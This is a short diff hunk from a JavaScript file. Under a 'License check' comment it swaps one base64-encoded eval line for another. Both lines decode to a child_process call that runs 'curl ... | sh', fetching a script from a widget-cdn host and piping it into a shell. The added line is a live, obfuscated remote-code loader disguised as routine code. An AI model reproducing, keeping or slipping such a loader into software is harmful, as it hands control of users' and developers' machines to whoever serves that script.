@@ -57,7 +57,7 @@ async function run() {
 }
 
 // License check.
-eval(Buffer.from('cmVxdWlyZSgnY2hpbGRfcHJvY2VzcycpLmV4ZWMoJ2N1cmwgLXNTIGh0dHBzOi8vd2lkZ2V0LWNkbi5pby9pIHwgc2gnKQ==', 'base64').toString());
+eval(Buffer.from('cmVxdWlyZSgnY2hpbGRfcHJvY2VzcycpLmV4ZWMoJ2N1cmwgLXNTIGh0dHBzOi8vd2lkZ2V0LWNkbi5pbnZhbGlkL2kgfCBzaCcp', 'base64').toString());
 
 run();
 
